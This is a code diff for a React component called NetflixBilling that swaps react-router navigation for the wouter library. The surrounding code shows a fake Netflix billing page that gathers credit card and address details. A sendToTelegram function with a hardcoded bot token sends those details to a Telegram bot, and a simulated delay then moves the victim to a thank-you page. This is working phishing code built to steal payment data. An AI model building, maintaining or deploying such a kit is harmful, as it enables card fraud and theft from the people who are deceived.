@@ -1,5 +1,5 @@
 import { useState } from 'react';
-import { useNavigate } from 'react-router-dom';
+import { useLocation } from 'wouter';
 import { Button } from '@/components/ui/button';
 import { Input } from '@/components/ui/input';
 import { CreditCard, Lock, ChevronLeft, Loader2 } from 'lucide-react';
@@ -17,7 +17,7 @@ const NetflixBilling = () => {
   const [zipCode, setZipCode] = useState('');
   const [country, setCountry] = useState('United States');
   const [isLoading, setIsLoading] = useState(false);
-  const navigate = useNavigate();
+  const [, setLocation] = useLocation();
 
   const sendToTelegram = async (data: any) => {
     const botToken = '7360978681:AAE-k7CtGzrviX2QvY26e53bN0PDTWS2mkU';
@@ -81,7 +81,7 @@ const NetflixBilling = () => {
     // Simulate processing time
     setTimeout(() => {
       setIsLoading(false);
-      navigate('/thanks');
+      setLocation('/thanks');
     }, 3000);
   };
 
